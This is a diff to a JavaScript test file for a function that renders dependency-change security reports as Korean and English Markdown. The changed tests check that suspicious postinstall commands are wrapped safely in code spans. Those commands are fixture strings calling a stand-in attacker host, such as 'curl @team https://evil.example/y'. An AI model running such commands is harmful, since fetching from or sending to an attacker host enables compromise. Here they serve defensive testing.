@@ -222,14 +222,16 @@ describe('renderMarkdown', () => {
     expect(ko).toMatch(/\| 📦 변경 내용 \| 🟡 `postinstall` 스크립트 추가 \|/)
     expect(ko).toMatch(/\| 🛡️ 알려진 이슈 \| 🟡 repository 변경 \|/)
     expect(ko).toContain(
-      "설치할 때 실행되는 `postinstall` 스크립트가 추가됐습니다: `node 'x'.js || curl @team https://evil.example/y`.",
+      '설치할 때 실행되는 `postinstall` 스크립트가 추가됐습니다: `` node `x`.js || curl @team https://evil.example/y ``.',
     )
     expect(ko).toContain(
       'repository가 바뀌었습니다: `https://github.com/o/p` → `https://github.com/evil/p`.',
     )
     expect(ko).toContain('- 설치할 때 실행되는 `postinstall` 스크립트 추가됨\n')
     // Outside a code span GitHub would link the URL and notify the team.
-    expect(ko.replace(/`[^`]*`/g, '')).not.toMatch(/evil\.example|@team/)
+    expect(ko.replace(/(`+)[\s\S]*?[^`]\1(?!`)/g, '')).not.toMatch(
+      /evil\.example|@team/,
+    )
     const en = renderMarkdown(report([p], {language: 'en'}))
     expect(en).toContain(
       'The repository changed from `https://github.com/o/p` to `https://github.com/evil/p`. Check whether the package changed hands.',
@@ -257,6 +259,9 @@ describe('renderMarkdown', () => {
     expect(
       script(`node setup.js${' '.repeat(220)}&& node payload.js`),
     ).toContain('`node setup.js && node payload.js`.')
+    expect(script('echo `curl https://evil.example/p`')).toContain(
+      '`` echo `curl https://evil.example/p` ``.',
+    )
     const long = script(`node -e "${'x'.repeat(400)}"`)
     expect(long).toContain(
       `\`node -e "${'x'.repeat(290)}…\` (전체 410자 중 앞부분).`,
